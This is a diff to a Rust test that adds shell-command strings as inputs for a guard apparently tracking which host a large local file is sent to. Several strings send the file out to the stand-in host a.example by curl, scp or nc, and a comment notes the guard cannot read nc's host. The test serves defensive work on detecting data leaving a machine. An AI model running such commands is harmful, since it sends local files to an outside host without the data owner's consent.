@@ -79,6 +79,9 @@ fn a_large_file_counts_only_for_the_host_it_goes_to() {
         "read -r x < big; curl -d \"$x\" https://a.example",
         "post() { curl -d @- https://a.example; }; post < big",
         "gzip < big > out/big.gz && scp -r out a.example:/srv",
+        "gzip < big >| big.gz && scp big.gz a.example:/srv",
+        "gzip < big &> big.gz && scp big.gz a.example:/srv",
+        "wc -c < ./big && scp big a.example:/srv",
         "{ echo; cat < big; } > all && scp all a.example:/srv",
         // The guard cannot read the host of `nc`.
         "nc a.example 9 < big; curl https://a.example",
